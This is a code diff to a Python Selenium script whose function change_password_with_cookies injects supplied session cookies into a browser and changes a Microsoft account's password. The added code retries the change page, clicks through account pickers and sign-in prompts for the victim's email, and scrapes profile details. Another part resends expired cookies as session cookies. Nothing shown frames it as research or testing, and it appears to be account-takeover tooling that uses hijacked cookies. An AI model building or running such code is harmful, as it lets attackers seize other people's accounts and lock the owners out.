@@ -19,6 +19,16 @@ SAMESITE = {
 }
 COUNTRIES = {country.name for country in pycountry.countries}
 
+CHANGE_URL = "https://account.live.com/password/Change"
+PROFILE_URL = "https://account.microsoft.com/profile"
+
+CHOOSER_SELECTORS = (
+    "//div[@data-testid='tile']",
+    "//div[@role='button']",
+    "//div[contains(@class,'tile')]",
+)
+PROMPT_LABELS = ("Yes", "Continue", "Stay signed in", "Sign in", "Next")
+
 DATA_DIR = os.environ.get("DATA_DIR") or os.path.join(
     os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "data"
 )
@@ -85,7 +95,7 @@ def normalize(cookie, now):
             except (TypeError, ValueError):
                 continue
             if val <= now:
-                continue  # expired: resend as a session cookie
+                continue
         if key in ("secure", "httpOnly"):
             val = bool(val)
         out[key] = val
@@ -109,6 +119,86 @@ def _identity(cookies):
         elif cookie["name"] == "MSPCID" and not cid:
             cid = cookie["value"]
     return email, cid
+
+
+def _visible_password_fields(driver):
+    out = []
+    for element in driver.find_elements(By.CSS_SELECTOR, "input[type='password']"):
+        try:
+            if element.is_displayed():
+                out.append(element)
+        except WebDriverException:
+            pass
+    return out
+
+
+def _settle(driver, email, timeout=25):
+    """Click through account pickers and consent prompts.
+
+    Returns "form" when a password field is usable, "done" when the change
+    already landed, "timeout" otherwise.
+    """
+    deadline = time.time() + timeout
+    while time.time() < deadline:
+        if _visible_password_fields(driver):
+            return "form"
+
+        try:
+            source = driver.page_source.lower()
+        except WebDriverException:
+            source = ""
+        if "password has been changed" in source or "your password was changed" in source:
+            return "done"
+
+        clicked = False
+        for selector in CHOOSER_SELECTORS:
+            try:
+                for element in driver.find_elements(By.XPATH, selector):
+                    try:
+                        if not element.is_displayed():
+                            continue
+                        if email.lower() not in (element.text or "").lower():
+                            continue
+                        element.click()
+                        print(f"[cookies] picked account tile via {selector}")
+                        clicked = True
+                        time.sleep(3)
+                        break
+                    except WebDriverException:
+                        continue
+            except WebDriverException:
+                continue
+            if clicked:
+                break
+        if clicked:
+            continue
+
+        for label in PROMPT_LABELS:
+            try:
+                for element in driver.find_elements(
+                    By.XPATH,
+                    f"//button[normalize-space()='{label}'] | "
+                    f"//*[@role='button'][normalize-space()='{label}']",
+                ):
+                    try:
+                        if not element.is_displayed():
+                            continue
+                        element.click()
+                        print(f"[cookies] dismissed prompt: {label}")
+                        clicked = True
+                        time.sleep(2)
+                        break
+                    except WebDriverException:
+                        continue
+            except WebDriverException:
+                continue
+            if clicked:
+                break
+
+        if not clicked:
+            time.sleep(1)
+
+    return "timeout"
 
 
 def _profile(driver):
@@ -135,17 +225,6 @@ def _profile(driver):
     return info
 
 
-def _password_fields(driver):
-    out = []
-    for element in driver.find_elements(By.CSS_SELECTOR, "input[type='password']"):
-        try:
-            if element.is_displayed():
-                out.append(element)
-        except WebDriverException:
-            pass
-    return out
-
-
 def _submit(driver, last_field):
     for selector in ("#iSignIn", "button[type='submit']", "input[type='submit']"):
         try:
@@ -162,7 +241,7 @@ def _await_result(driver, timeout=25):
     deadline = time.time() + timeout
     while time.time() < deadline:
         try:
-            if len(_password_fields(driver)) < 2:
+            if len(_visible_password_fields(driver)) < 2:
                 return True
         except WebDriverException:
             pass
@@ -220,27 +299,39 @@ def change_password_with_cookies(cookie_text, new_password, uid=0):
                 except Exception as exc:
                     print(f"[cookies] skip {cookie['name']}: {exc}")
 
-        try:
-            driver.get("https://account.microsoft.com/profile")
-        except TimeoutException:
-            pass
-        time.sleep(3)
-
-        if driver.find_elements(By.LINK_TEXT, "Sign in"):
-            return {"error": "session_invalid", "email": email, "cid": cid}
-
         info = {"email": email, "cid": cid}
-        info.update(_profile(driver))
-        print(f"[cookies] session valid for {email}")
+        fields = []
 
-        try:
-            driver.get("https://account.live.com/password/Change")
-        except TimeoutException:
-            pass
-        time.sleep(4)
+        for attempt in range(3):
+            try:
+                driver.get(CHANGE_URL)
+            except TimeoutException:
+                pass
+            state = _settle(driver, email)
+            fields = _visible_password_fields(driver)
+            print(f"[cookies] attempt {attempt + 1}/3 state={state} fields={len(fields)}")
+            if fields or state == "done":
+                break
 
-        fields = _password_fields(driver)
-        if not fields:
+            try:
+                driver.get(PROFILE_URL)
+                _settle(driver, email, timeout=10)
+                info.update(_profile(driver))
+            except TimeoutException:
+                pass
+            time.sleep(3)
+
+        if not info.get("name") and not fields:
+            try:
+                driver.get(PROFILE_URL)
+                _settle(driver, email, timeout=10)
+                info.update(_profile(driver))
+            except TimeoutException:
+                pass
+
+        if not fields and not info.get("name"):
+            if driver.find_elements(By.LINK_TEXT, "Sign in"):
+                return {"error": "session_invalid", **info}
             return {"error": "form_not_found", "screenshot": _screenshot(driver, uid), **info}
 
         if len(fields) >= 3:
